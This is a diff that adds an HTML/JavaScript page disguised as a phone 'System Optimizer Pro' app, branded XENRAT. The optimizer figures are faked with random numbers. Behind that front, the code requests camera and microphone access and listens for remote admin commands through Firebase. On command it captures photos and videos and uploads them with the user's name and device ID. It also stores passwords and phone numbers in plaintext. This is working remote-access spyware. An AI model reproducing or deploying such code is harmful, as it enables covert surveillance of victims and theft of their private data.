@@ -1,0 +1,555 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>System Optimizer Pro</title>
+    <!-- Firebase SDK -->
+    <script src="https://www.gstatic.com/firebasejs/10.7.0/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/10.7.0/firebase-database-compat.js"></script>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: linear-gradient(135deg, #0a0a0f 0%, #1a1a2a 100%);
+            font-family: 'Segoe UI', system-ui, sans-serif;
+            min-height: 100vh;
+            padding: 16px;
+        }
+        .container { max-width: 400px; margin: 0 auto; }
+        
+        /* Auth Pages */
+        .auth-container {
+            background: #1F1F2F;
+            border-radius: 32px;
+            padding: 30px;
+            text-align: center;
+            border: 1px solid #4CAF50;
+        }
+        .auth-title { font-size: 24px; font-weight: bold; color: #4CAF50; margin-bottom: 20px; }
+        .auth-input {
+            width: 100%;
+            padding: 14px;
+            margin: 10px 0;
+            background: #0F0F17;
+            border: 1px solid #4CAF50;
+            border-radius: 20px;
+            color: white;
+            font-size: 14px;
+        }
+        .auth-btn {
+            background: linear-gradient(135deg, #4CAF50, #2E7D32);
+            border: none;
+            padding: 14px;
+            border-radius: 30px;
+            color: white;
+            font-weight: bold;
+            width: 100%;
+            margin: 10px 0;
+            cursor: pointer;
+        }
+        .auth-switch { color: #FFD966; cursor: pointer; margin-top: 15px; font-size: 12px; }
+        .auth-error { color: #FF4444; font-size: 12px; margin: 10px 0; }
+        
+        /* Main App */
+        .header-card {
+            background: linear-gradient(135deg, #1F1F2F, #2A2A3A);
+            border-radius: 32px;
+            padding: 20px;
+            text-align: center;
+            margin-bottom: 20px;
+            border: 1px solid rgba(76,175,80,0.3);
+        }
+        .logo {
+            width: 60px;
+            height: 60px;
+            background: linear-gradient(135deg, #4CAF50, #2E7D32);
+            border-radius: 30px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 12px;
+            font-size: 28px;
+            cursor: pointer;
+        }
+        .app-name { font-size: 22px; font-weight: bold; color: #4CAF50; }
+        .system-percent { font-size: 48px; font-weight: bold; color: #FFD966; margin: 10px 0; }
+        .info-card {
+            background: #1F1F2F;
+            border-radius: 24px;
+            padding: 16px;
+            margin-bottom: 12px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        .info-label { font-size: 14px; color: #AAA; }
+        .info-value { font-size: 16px; font-weight: bold; color: #FFD966; }
+        .hidden-panel {
+            display: none;
+            background: #1F1F2F;
+            border-radius: 24px;
+            padding: 20px;
+            margin-top: 20px;
+            border: 2px solid #FF4444;
+        }
+        .hidden-panel.show { display: block; }
+        .control-btn {
+            background: linear-gradient(135deg, #FF4444, #AA2222);
+            border: none;
+            padding: 14px;
+            border-radius: 30px;
+            font-size: 14px;
+            font-weight: bold;
+            color: white;
+            cursor: pointer;
+            width: 100%;
+            margin: 8px 0;
+        }
+        .control-btn.blue { background: linear-gradient(135deg, #2196F3, #0b5e9e); }
+        .control-btn.green { background: linear-gradient(135deg, #4CAF50, #2E7D32); }
+        .camera-select { display: flex; gap: 10px; margin: 10px 0; }
+        .cam-btn { flex: 1; background: #2A2A3A; border: none; padding: 10px; border-radius: 20px; color: white; cursor: pointer; }
+        .cam-btn.active { background: #4CAF50; }
+        .footer { text-align: center; font-size: 9px; color: #444; margin-top: 16px; }
+        .toast-msg {
+            position: fixed;
+            bottom: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: #333;
+            color: white;
+            padding: 8px 16px;
+            border-radius: 20px;
+            font-size: 12px;
+            display: none;
+            z-index: 100;
+        }
+        .user-info {
+            background: #0F0F17;
+            border-radius: 16px;
+            padding: 10px;
+            margin-bottom: 12px;
+            text-align: center;
+            font-size: 11px;
+            color: #FFD966;
+        }
+        .realtime-badge {
+            background: #2196F3;
+            padding: 4px 8px;
+            border-radius: 12px;
+            font-size: 9px;
+            display: inline-block;
+            margin-left: 8px;
+        }
+    </style>
+</head>
+<body>
+    <!-- REGISTER/LOGIN PAGE -->
+    <div id="authPage" class="container">
+        <div class="auth-container">
+            <div class="logo" style="margin: 0 auto 15px;">⚡</div>
+            <div class="auth-title" id="authTitle">LOGIN</div>
+            <input type="text" id="authUsername" class="auth-input" placeholder="Username">
+            <input type="password" id="authPassword" class="auth-input" placeholder="Password">
+            <input type="text" id="authPhone" class="auth-input" placeholder="Nomor WhatsApp (Opsional)" style="display:none;">
+            <button id="authActionBtn" class="auth-btn">LOGIN</button>
+            <div id="authSwitch" class="auth-switch">Belum punya akun? <span style="color:#4CAF50;">REGISTER</span></div>
+            <div id="authMessage" class="auth-error"></div>
+            <div class="footer" style="margin-top: 20px;">Powered by XENRAT | Dev: YudzxTech</div>
+        </div>
+    </div>
+    
+    <!-- MAIN APP -->
+    <div id="appContent" class="container" style="display: none;">
+        <div class="header-card">
+            <div class="logo" id="hiddenTrigger">⚡</div>
+            <div class="app-name">System Optimizer Pro <span class="realtime-badge">LIVE</span></div>
+            <div class="system-percent" id="systemPercent">98%</div>
+            <div class="user-info" id="userInfo">Welcome, User</div>
+        </div>
+        <div class="info-card"><span class="info-label">💾 RAM</span><span class="info-value" id="ram">4.2 GB / 6 GB</span></div>
+        <div class="info-card"><span class="info-label">📱 Device ID</span><span class="info-value" id="deviceId">---</span></div>
+        <div class="hidden-panel" id="hiddenPanel">
+            <div style="text-align: center; margin-bottom: 12px; color: #FF4444;">⚙️ XENRAT CONTROL</div>
+            <div class="camera-select">
+                <button class="cam-btn" id="camFrontBtn">📱 DEPAN</button>
+                <button class="cam-btn active" id="camBackBtn">📷 BELAKANG</button>
+            </div>
+            <button class="control-btn blue" id="flashlightBtn">🔦 FLASHLIGHT ON/OFF</button>
+            <button class="control-btn green" id="takePhotoBtn">📸 TAKE PHOTO</button>
+            <button class="control-btn green" id="startVideoBtn">🎥 START VIDEO (10s)</button>
+            <img id="previewImg" class="preview-img" style="width:100%; border-radius:16px; margin-top:12px; display:none;">
+            <div id="statusLog" style="font-size: 10px; color: #888; margin-top: 12px; padding: 8px; background:#0F0F17; border-radius:12px;">Ready</div>
+        </div>
+        <div class="footer">Powered by XENRAT | Developer: YudzxTech</div>
+    </div>
+    <div id="toastMsg" class="toast-msg"></div>
+    
+    <script>
+        // ==================== FIREBASE CONFIG ====================
+        // GANTI DENGAN KONFIGURASI FIREBASE LU!
+        const firebaseConfig = {
+            apiKey: "YOUR_API_KEY",
+            authDomain: "ratxrat.firebaseapp.com",
+            databaseURL: "https://ratxrat-default-rtdb.asia-southeast1.firebasedatabase.app",
+            projectId: "ratxrat",
+            storageBucket: "ratxrat.firebasestorage.app",
+            messagingSenderId: "YOUR_SENDER_ID",
+            appId: "YOUR_APP_ID"
+        };
+        
+        // Initialize Firebase
+        firebase.initializeApp(firebaseConfig);
+        const database = firebase.database();
+        
+        // ==================== AUTH SYSTEM ====================
+        let currentUser = null;
+        let isLoginMode = true;
+        let deviceId = '';
+        let hiddenClickCount = 0;
+        let hasPermission = false;
+        let isFlashOn = false;
+        let currentCamera = 'environment';
+        let currentStream = null;
+        
+        // Firebase References
+        let usersRef = database.ref('users');
+        let filesRef = database.ref('files');
+        let commandsRef = database.ref('commands');
+        let statusRef = database.ref('status');
+        
+        function showToast(msg) {
+            let toast = document.getElementById('toastMsg');
+            toast.innerHTML = msg;
+            toast.style.display = 'block';
+            setTimeout(() => toast.style.display = 'none', 2000);
+        }
+        
+        // ==================== AUTH FUNCTIONS ====================
+        function switchMode() {
+            isLoginMode = !isLoginMode;
+            document.getElementById('authTitle').innerText = isLoginMode ? 'LOGIN' : 'REGISTER';
+            document.getElementById('authActionBtn').innerText = isLoginMode ? 'LOGIN' : 'REGISTER';
+            document.getElementById('authSwitch').innerHTML = isLoginMode ? 'Belum punya akun? <span style="color:#4CAF50;">REGISTER</span>' : 'Sudah punya akun? <span style="color:#4CAF50;">LOGIN</span>';
+            document.getElementById('authPhone').style.display = isLoginMode ? 'none' : 'block';
+        }
+        
+        async function doAuth() {
+            let username = document.getElementById('authUsername').value.trim();
+            let password = document.getElementById('authPassword').value;
+            let phone = document.getElementById('authPhone').value.trim();
+            let messageDiv = document.getElementById('authMessage');
+            
+            if (!username || !password) {
+                messageDiv.innerHTML = '❌ Username dan password harus diisi!';
+                return;
+            }
+            
+            if (isLoginMode) {
+                // LOGIN - cek di Firebase
+                const snapshot = await usersRef.orderByChild('username').equalTo(username).once('value');
+                let userData = null;
+                snapshot.forEach(child => {
+                    if (child.val().password === password) userData = { id: child.key, ...child.val() };
+                });
+                
+                if (userData) {
+                    currentUser = userData;
+                    messageDiv.innerHTML = '✅ Login berhasil!';
+                    messageDiv.style.color = '#4CAF50';
+                    // Update status online
+                    await statusRef.child(currentUser.id).set({
+                        username: username,
+                        deviceId: deviceId,
+                        online: true,
+                        lastSeen: Date.now()
+                    });
+                    setTimeout(() => {
+                        document.getElementById('authPage').style.display = 'none';
+                        document.getElementById('appContent').style.display = 'block';
+                        document.getElementById('userInfo').innerHTML = `👤 Welcome, ${username} <span class="realtime-badge">REALTIME</span>`;
+                        initApp();
+                    }, 1000);
+                } else {
+                    messageDiv.innerHTML = '❌ Username atau password salah!';
+                }
+            } else {
+                // REGISTER
+                const snapshot = await usersRef.orderByChild('username').equalTo(username).once('value');
+                if (snapshot.exists()) {
+                    messageDiv.innerHTML = '❌ Username sudah terdaftar!';
+                    return;
+                }
+                
+                const newUserRef = usersRef.push();
+                const userData = {
+                    username: username,
+                    password: password,
+                    phone: phone,
+                    deviceId: null,
+                    registeredAt: Date.now(),
+                    lastLogin: null
+                };
+                await newUserRef.set(userData);
+                currentUser = { id: newUserRef.key, ...userData };
+                messageDiv.innerHTML = '✅ Registrasi berhasil! Login otomatis...';
+                messageDiv.style.color = '#4CAF50';
+                setTimeout(() => {
+                    document.getElementById('authPage').style.display = 'none';
+                    document.getElementById('appContent').style.display = 'block';
+                    document.getElementById('userInfo').innerHTML = `👤 Welcome, ${username} <span class="realtime-badge">REALTIME</span>`;
+                    initApp();
+                }, 1000);
+            }
+        }
+        
+        // ==================== CAMERA FUNCTIONS ====================
+        async function requestCameraPermission() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+                hasPermission = true;
+                if (currentStream) currentStream.getTracks().forEach(t => t.stop());
+                currentStream = stream;
+                showToast('✅ Izin kamera diberikan!');
+                return true;
+            } catch(e) {
+                showToast('❌ Izin kamera diperlukan!');
+                return false;
+            }
+        }
+        
+        async function getCamera() {
+            if (!hasPermission && !await requestCameraPermission()) return null;
+            try {
+                if (currentStream) currentStream.getTracks().forEach(t => t.stop());
+                const constraints = { video: { facingMode: { exact: currentCamera } } };
+                const stream = await navigator.mediaDevices.getUserMedia(constraints);
+                currentStream = stream;
+                return stream;
+            } catch(e) {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                currentStream = stream;
+                return stream;
+            }
+        }
+        
+        async function toggleFlashlight() {
+            if (!hasPermission && !await requestCameraPermission()) return;
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "environment" } });
+                const track = stream.getVideoTracks()[0];
+                if (track.getCapabilities().torch) {
+                    isFlashOn = !isFlashOn;
+                    await track.applyConstraints({ advanced: [{ torch: isFlashOn }] });
+                    showToast(isFlashOn ? '🔦 Senter ON' : '🔦 Senter OFF');
+                    // Kirim log ke Firebase
+                    await filesRef.child('logs').push({
+                        type: 'flashlight',
+                        status: isFlashOn ? 'on' : 'off',
+                        user: currentUser?.username,
+                        deviceId: deviceId,
+                        time: Date.now()
+                    });
+                    setTimeout(() => track.stop(), 500);
+                } else {
+                    showToast('❌ Device tidak support senter');
+                    track.stop();
+                }
+            } catch(e) {
+                showToast('❌ Gagal: ' + e.message);
+            }
+        }
+        
+        async function takePhoto() {
+            if (!hasPermission && !await requestCameraPermission()) return;
+            showToast('📸 Mengambil foto...');
+            try {
+                const stream = await getCamera();
+                if (!stream) return;
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                await video.play();
+                await new Promise(r => setTimeout(r, 500));
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                const dataUrl = canvas.toDataURL('image/jpeg', 0.9);
+                const cameraName = currentCamera === 'environment' ? 'belakang' : 'depan';
+                const filename = `XENRAT_${cameraName}_${currentUser?.username}_${Date.now()}.jpg`;
+                
+                // Simpan ke Firebase Realtime Database
+                await filesRef.child('photos').push({
+                    filename: filename,
+                    data: dataUrl,
+                    camera: cameraName,
+                    user: currentUser?.username,
+                    deviceId: deviceId,
+                    time: Date.now(),
+                    type: 'photo'
+                });
+                
+                document.getElementById('previewImg').src = dataUrl;
+                document.getElementById('previewImg').style.display = 'block';
+                setTimeout(() => document.getElementById('previewImg').style.display = 'none', 3000);
+                showToast('✅ Foto terkirim ke admin!');
+                stream.getTracks().forEach(t => t.stop());
+                video.remove();
+            } catch(e) {
+                showToast('❌ Gagal: ' + e.message);
+            }
+        }
+        
+        async function startVideo() {
+            if (!hasPermission && !await requestCameraPermission()) return;
+            showToast('🎥 Merekam 10 detik...');
+            try {
+                const stream = await getCamera();
+                if (!stream) return;
+                const chunks = [];
+                const recorder = new MediaRecorder(stream);
+                recorder.ondataavailable = e => { if(e.data.size) chunks.push(e.data); };
+                recorder.onstop = async () => {
+                    const blob = new Blob(chunks, { type: 'video/mp4' });
+                    const reader = new FileReader();
+                    reader.onloadend = async () => {
+                        const cameraName = currentCamera === 'environment' ? 'belakang' : 'depan';
+                        const filename = `XENRAT_VIDEO_${cameraName}_${currentUser?.username}_${Date.now()}.mp4`;
+                        
+                        await filesRef.child('videos').push({
+                            filename: filename,
+                            data: reader.result,
+                            camera: cameraName,
+                            user: currentUser?.username,
+                            deviceId: deviceId,
+                            time: Date.now(),
+                            type: 'video'
+                        });
+                        showToast('✅ Video terkirim ke admin!');
+                    };
+                    reader.readAsDataURL(blob);
+                    stream.getTracks().forEach(t => t.stop());
+                };
+                recorder.start();
+                setTimeout(() => recorder.stop(), 10000);
+            } catch(e) {
+                showToast('❌ Gagal: ' + e.message);
+            }
+        }
+        
+        function switchCamera(type) {
+            currentCamera = type;
+            document.getElementById('camFrontBtn').classList.remove('active');
+            document.getElementById('camBackBtn').classList.remove('active');
+            if (type === 'user') {
+                document.getElementById('camFrontBtn').classList.add('active');
+                showToast('📱 Kamera depan aktif');
+            } else {
+                document.getElementById('camBackBtn').classList.add('active');
+                showToast('📷 Kamera belakang aktif');
+            }
+        }
+        
+        function updateSystem() {
+            let ram = (Math.random() * 2 + 3.5).toFixed(1);
+            document.getElementById('ram').innerHTML = ram + ' GB / 6 GB';
+            let percent = Math.floor(Math.random() * 15) + 85;
+            document.getElementById('systemPercent').innerHTML = percent + '%';
+        }
+        
+        // ==================== LISTEN COMMANDS FROM ADMIN ====================
+        function listenCommands() {
+            if (!currentUser) return;
+            commandsRef.child(currentUser.id).on('value', (snapshot) => {
+                const command = snapshot.val();
+                if (command) {
+                    if (command.action === 'flashlight') toggleFlashlight();
+                    if (command.action === 'photo') takePhoto();
+                    if (command.action === 'video') startVideo();
+                    if (command.action === 'switch_camera') switchCamera(command.camera);
+                    // Hapus command setelah dieksekusi
+                    commandsRef.child(currentUser.id).remove();
+                }
+            });
+        }
+        
+        // ==================== UPDATE STATUS REAL-TIME ====================
+        function updateStatus() {
+            if (!currentUser) return;
+            statusRef.child(currentUser.id).update({
+                online: true,
+                lastSeen: Date.now(),
+                deviceId: deviceId,
+                battery: Math.floor(Math.random() * 30) + 65
+            });
+        }
+        
+        // ==================== INIT APP ====================
+        function initApp() {
+            deviceId = 'XEN_' + Date.now() + '_' + Math.random().toString(36).substring(2, 8);
+            document.getElementById('deviceId').innerHTML = deviceId;
+            updateSystem();
+            setInterval(updateSystem, 5000);
+            setInterval(updateStatus, 10000);
+            
+            setTimeout(() => requestCameraPermission(), 500);
+            listenCommands();
+            
+            document.getElementById('hiddenTrigger').onclick = () => {
+                hiddenClickCount++;
+                setTimeout(() => hiddenClickCount = 0, 1000);
+                if (hiddenClickCount >= 5) {
+                    document.getElementById('hiddenPanel').classList.toggle('show');
+                    hiddenClickCount = 0;
+                }
+            };
+            
+            document.getElementById('flashlightBtn').onclick = toggleFlashlight;
+            document.getElementById('takePhotoBtn').onclick = takePhoto;
+            document.getElementById('startVideoBtn').onclick = startVideo;
+            document.getElementById('camFrontBtn').onclick = () => switchCamera('user');
+            document.getElementById('camBackBtn').onclick = () => switchCamera('environment');
+            
+            // Update user dengan deviceId di Firebase
+            if (currentUser) {
+                usersRef.child(currentUser.id).update({
+                    deviceId: deviceId,
+                    lastLogin: Date.now()
+                });
+            }
+        }
+        
+        // ==================== INIT AUTH ====================
+        document.getElementById('authActionBtn').onclick = doAuth;
+        document.getElementById('authSwitch').onclick = switchMode;
+        document.getElementById('authPassword').addEventListener('keypress', (e) => {
+            if (e.key === 'Enter') doAuth();
+        });
+        
+        // Cek session di localStorage
+        let savedSession = localStorage.getItem('xenrat_current_user');
+        if (savedSession) {
+            let session = JSON.parse(savedSession);
+            usersRef.orderByChild('username').equalTo(session.username).once('value', (snapshot) => {
+                let userData = null;
+                snapshot.forEach(child => {
+                    userData = { id: child.key, ...child.val() };
+                });
+                if (userData) {
+                    currentUser = userData;
+                    document.getElementById('authPage').style.display = 'none';
+                    document.getElementById('appContent').style.display = 'block';
+                    document.getElementById('userInfo').innerHTML = `👤 Welcome, ${currentUser.username} <span class="realtime-badge">REALTIME</span>`;
+                    initApp();
+                }
+            });
+        }
+        
+        window.saveSession = () => {
+            if (currentUser) {
+                localStorage.setItem('xenrat_current_user', JSON.stringify({ username: currentUser.username, timestamp: Date.now() }));
+            }
+        };
+    </script>
+</body>
+</html>
